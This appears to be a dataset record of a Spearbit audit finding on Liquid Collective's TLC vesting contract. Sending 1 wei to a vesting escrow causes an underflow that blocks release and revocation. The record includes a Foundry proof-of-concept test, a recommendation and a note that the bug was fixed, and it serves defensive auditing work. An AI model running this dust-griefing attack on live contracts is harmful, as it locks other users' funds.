@@ -1,0 +1,109 @@
+{
+  "assignment": {
+    "category": "dos",
+    "modes": [
+      "direct"
+    ],
+    "rule_ids": [
+      "dos.revert_on_dust"
+    ],
+    "subcategory": "revert_on_dust"
+  },
+  "finding": {
+    "auditfirm_id": "6",
+    "auditfirms_auditfirm": {
+      "logo_square": "spearbit_square.png",
+      "name": "Spearbit"
+    },
+    "bookmarked": false,
+    "content": "## Severity: Critical Risk\n\n## Context:\n- `ERC20VestableVotesUpgradeable.1.sol#L132-L134`\n- `ERC20VestableVotesUpgradeable.1.sol#L137-L139`\n- `ERC20VestableVotesUpgradeable.1.sol#L86-L97`\n- `ERC20VestableVotesUpgradeable.1.sol#L353`\n\n## Description:\nAn external user who owns some TLC tokens could DOS the vesting schedule of any user by sending just 1 wei of TLC to the escrow address related to the vesting schedule. By doing that:\n- The creator of the vesting schedule will not be able to revoke the vesting schedule.\n- The beneficiary of the vesting schedule will not be able to release any vested tokens until the end of the vesting schedule.\n- Any external contracts or dApps will not be able to call `computeVestingReleasableAmount`.\n\nIn practice, all the functions that internally call `_computeVestingReleasableAmount` will revert because of an underflow error when called before the vesting schedule ends. The underflow error is thrown because, when called before the schedule ends, `_computeVestingReleasableAmount` will enter the `if (_time < _vestingSchedule.end)` branch and will try to compute:\n\n```solidity\nuint256 releasedAmount = _computeVestedAmount(_vestingSchedule, _vestingSchedule.end) - balanceOf(_escrow);\n```\n\nIn this case, `_computeVestedAmount(_vestingSchedule, _vestingSchedule.end)` will always be lower than `balanceOf(_escrow)` and the contract will revert with an underflow error. When the vesting period ends, the contract will not enter the `if (_time < _vestingSchedule.end)` and the user will be able to gain the whole vested amount plus the extra amount of TLC sent to the escrow account by the malicious user.\n\n## Scenario:\n1. Bob owns 1 TLC token.\n2. Alluvial creates a vesting schedule for Alice like the following example:\n   ```solidity\n   createVestingSchedule(\n       VestingSchedule({\n           start: block.timestamp,\n           cliffDuration: 1 days,\n           lockDuration: 0,\n           duration: 10 days,\n           period: 1 days,\n           amount: 10,\n           beneficiary: alice,\n           delegatee: address(0),\n           revocable: true\n       })\n   );\n   ```\n3. Bob sends 1 TLC token to the vesting schedule escrow account of the Alice vesting schedule.\n4. After the cliff period, Alice should be able to release 1 TLC token. Because now `balanceOf(_escrow)` is 11, it will underflow as `_computeVestedAmount(_vestingSchedule, _vestingSchedule.end)` returns 10.\n\nFind below a test case showing all three different DOS scenarios:\n\n```solidity\n// SPDX-License-Identifier: MIT\npragma solidity 0.8.10;\n\nimport \"forge-std/Test.sol\";\nimport \"../src/TLC.1.sol\";\n\ncontract WrappedTLC is TLCV1 {\n    function deterministicVestingEscrow(uint256 _index) external view returns (address escrow) {\n        return _deterministicVestingEscrow(_index);\n    }\n}\n\ncontract SpearVestTest is Test {\n    WrappedTLC internal tlc;\n    address internal escrowImplem;\n    address internal initAccount;\n    address internal bob;\n    address internal alice;\n    address internal carl;\n\n    function setUp() public {\n        initAccount = makeAddr(\"init\");\n        bob = makeAddr(\"bob\");\n        alice = makeAddr(\"alice\");\n        carl = makeAddr(\"carl\");\n        tlc = new WrappedTLC();\n        tlc.initTLCV1(initAccount);\n    }\n\n    function testDOSReleaseVestingSchedule() public {\n        // send Bob 1 vote token\n        vm.prank(initAccount);\n        tlc.transfer(bob, 1);\n        // create a vesting schedule for Alice\n        vm.prank(initAccount);\n        createVestingSchedule(\n            VestingSchedule({\n                start: block.timestamp,\n                cliffDuration: 1 days,\n                lockDuration: 0,\n                duration: 10 days,\n                period: 1 days,\n                amount: 10,\n                beneficiary: alice,\n                delegatee: address(0),\n                revocable: true\n            })\n        );\n\n        address aliceEscrow = tlc.deterministicVestingEscrow(0);\n        // Bob sends one token directly to the Escrow contract of Alice\n        vm.prank(bob);\n        tlc.transfer(aliceEscrow, 1);\n        // Cliff period has passed and Alice tries to get the first batch of the vested token\n        vm.warp(block.timestamp + 1 days);\n        vm.prank(alice);\n        // The transaction will revert for UNDERFLOW because now the balance of the escrow has been\n        // increased externally\n        vm.expectRevert(stdError.arithmeticError);\n        tlc.releaseVestingSchedule(0);\n        // Warp at the vesting schedule period end\n        vm.warp(block.timestamp + 9 days);\n        // Alice is able to get the whole vesting schedule amount plus the token sent by the attacker to the escrow contract\n        vm.prank(alice);\n        tlc.releaseVestingSchedule(0);\n        assertEq(tlc.balanceOf(alice), 11);\n    }\n\n    function testDOSRevokeVestingSchedule() public {\n        // send Bob 1 vote token\n        vm.prank(initAccount);\n        tlc.transfer(bob, 1);\n        // create a vesting schedule for Alice\n        vm.prank(initAccount);\n        createVestingSchedule(\n            VestingSchedule({\n                start: block.timestamp,\n                cliffDuration: 1 days,\n                lockDuration: 0,\n                duration: 10 days,\n                period: 1 days,\n                amount: 10,\n                beneficiary: alice,\n                delegatee: address(0),\n                revocable: true\n            })\n        );\n\n        address aliceEscrow = tlc.deterministicVestingEscrow(0);\n        // Bob sends one token directly to the Escrow contract of Alice\n        vm.prank(bob);\n        tlc.transfer(aliceEscrow, 1);\n        // The creator decides to revoke the vesting schedule before the end timestamp\n        // It will throw an underflow error\n        vm.prank(initAccount);\n        vm.expectRevert(stdError.arithmeticError);\n        tlc.revokeVestingSchedule(0, uint64(block.timestamp + 1));\n    }\n\n    function testDOSComputeVestingReleasableAmount() public {\n        // send Bob 1 vote token\n        vm.prank(initAccount);\n        tlc.transfer(bob, 1);\n        // create a vesting schedule for Alice\n        vm.prank(initAccount);\n        createVestingSchedule(\n            VestingSchedule({\n                start: block.timestamp,\n                cliffDuration: 1 days,\n                lockDuration: 0,\n                duration: 10 days,\n                period: 1 days,\n                amount: 10,\n                beneficiary: alice,\n                delegatee: address(0),\n                revocable: true\n            })\n        );\n\n        address aliceEscrow = tlc.deterministicVestingEscrow(0);\n        // Bob sends one token directly to the Escrow contract of Alice\n        vm.prank(bob);\n        tlc.transfer(aliceEscrow, 1);\n        vm.expectRevert(stdError.arithmeticError);\n        uint256 releasableAmount = tlc.computeVestingReleasableAmount(0);\n        // Warp to the end of the vesting schedule\n        vm.warp(block.timestamp + 10 days);\n        releasableAmount = tlc.computeVestingReleasableAmount(0);\n        assertEq(releasableAmount, 11);\n    }\n    \n    struct VestingSchedule {\n        uint256 start;\n        uint256 cliffDuration;\n        uint256 lockDuration;\n        uint256 duration;\n        uint256 period;\n        uint256 amount;\n        address beneficiary;\n        address delegatee;\n        bool revocable;\n    }\n    \n    function createVestingSchedule(VestingSchedule memory config) internal returns (uint256) {\n        return createVestingScheduleStackOptimized(config);\n    }\n    \n    function createVestingScheduleStackOptimized(VestingSchedule memory config) internal returns (uint256) {\n        return tlc.createVestingSchedule(\n            uint64(config.start),\n            uint32(config.cliffDuration),\n            uint32(config.duration),\n            uint32(config.period),\n            uint32(config.lockDuration),\n            config.revocable,\n            config.amount,\n            config.beneficiary,\n            config.delegatee\n        );\n    }\n}\n```\n\n## Recommendation:\nConsider re-implementing how the contract accounts for the amount of released tokens of a vesting schedule to avoid this situation. In case the new implementation does not rely anymore on `balanceOf(_escrow)`, remember that tokens sent directly to the escrow account would be stuck forever.\n\n**Alluvial:** Fixed in liquid-collective/liquid-collective-protocol@7870787 by introducing a new variable inside the user vesting schedule named `releasedAmount` that tracks the already released amount and cannot be manipulated by an external attacker.  \n**Spearbit:** Fixed.",
+    "contest_id": "",
+    "contest_link": "https://github.com/spearbit/portfolio/blob/master/pdfs/LiquidCollective2-Spearbit-Security-Review.pdf",
+    "contest_prize_txt": "",
+    "finders_count": 4,
+    "firm_logo_square": "spearbit_square.png",
+    "firm_name": "Spearbit",
+    "general_score": 4,
+    "github_link": "",
+    "id": "7003",
+    "impact": "HIGH",
+    "issues_issue_finders": [
+      {
+        "wardens_warden": {
+          "handle": "Danyal Ellahi"
+        }
+      },
+      {
+        "wardens_warden": {
+          "handle": "Emanuele Ricci"
+        }
+      },
+      {
+        "wardens_warden": {
+          "handle": "Optimum"
+        }
+      },
+      {
+        "wardens_warden": {
+          "handle": "Matt Eccentricexit"
+        }
+      }
+    ],
+    "issues_issuetagscore": [
+      {
+        "tags_tag": {
+          "title": "Revert By Sending Dust"
+        }
+      }
+    ],
+    "kind": "PDF",
+    "pdf_link": "https://solodit-bucket.s3.amazonaws.com/storage/reports/spearbit/LiquidCollective2-Spearbit-Security-Review.pdf",
+    "pdf_page_from": 9,
+    "protocol_id": "53",
+    "protocol_name": "Liquid Collective",
+    "protocols_protocol": {
+      "name": "Liquid Collective",
+      "protocols_protocolcategoryscore": [
+        {
+          "protocols_protocolcategory": {
+            "title": "Staking Pool"
+          },
+          "score": 67.10914421941607
+        },
+        {
+          "protocols_protocolcategory": {
+            "title": "Liquid Staking"
+          },
+          "score": 0.5
+        },
+        {
+          "protocols_protocolcategory": {
+            "title": "Services"
+          },
+          "score": 0.5
+        },
+        {
+          "protocols_protocolcategory": {
+            "title": "Yield Aggregator"
+          },
+          "score": 0.5
+        },
+        {
+          "protocols_protocolcategory": {
+            "title": "Cross Chain"
+          },
+          "score": 0.5
+        }
+      ]
+    },
+    "quality_score": 5,
+    "read": false,
+    "report_date": {},
+    "slug": "a-malicious-user-could-dos-a-vesting-schedule-by-sending-only-1-wei-oftlcto-the-vesting-escrow-spearbit-liquid-collective-pdf",
+    "source_link": "https://github.com/spearbit/portfolio/blob/master/pdfs/LiquidCollective2-Spearbit-Security-Review.pdf",
+    "sponsor_link": "",
+    "sponsor_name": "",
+    "summary": "\nThis bug report is about an external user being able to DOS the vesting schedule of any user by sending just 1 wei of TLC to the escrow address related to the vesting schedule. This would prevent the creator of the vesting schedule from revoking it, the beneficiary from releasing any vested tokens until the end of the vesting schedule, and any external contracts or dApps from calling computeVestingReleasableAmount. This is due to an underflow error that is thrown when the _computeVestedAmount(_vestingSchedule, _vestingSchedule.end) is lower than balanceOf(_escrow). This can be tested with a test case where Bob sends 1 TLC token to the vesting schedule escrow account of Alice, after the cliff period Alice tries to get the first batch of vested token and the transaction reverts for UNDERFLOW due to the increased balance of the escrow.\n\nThe recommendation is to re-implement how the contract accounts for the amount of released tokens of a vesting schedule to avoid this situation. It is also important to remember that tokens sent directly to the escrow account would be stuck forever. Alluvial fixed this bug by introducing a new variable inside the user vesting schedule named releasedAmount that tracks the already released amount and cannot be manipulated by an external attacker. Spearbit also fixed this issue.",
+    "title": "A malicious user could DOS a vesting schedule by sending only 1 wei ofTLCto the vesting escrow address"
+  }
+}
